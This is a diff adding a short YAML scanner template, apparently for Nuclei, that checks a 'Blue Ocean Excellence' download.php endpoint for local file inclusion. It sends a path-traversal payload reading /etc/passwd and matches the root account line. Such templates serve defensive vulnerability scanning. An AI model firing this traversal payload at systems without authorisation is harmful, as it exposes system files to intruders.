@@ -1,0 +1,22 @@
+id: blue-ocean-excellence-lfi
+info:
+  name: Blue Ocean Excellence - Local File Inclusion
+  severity: high
+  tags:
+  - blue-ocean
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/download.php?file=../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - toor:[x*]:0:0
+  - type: status
+    status:
+    - 200
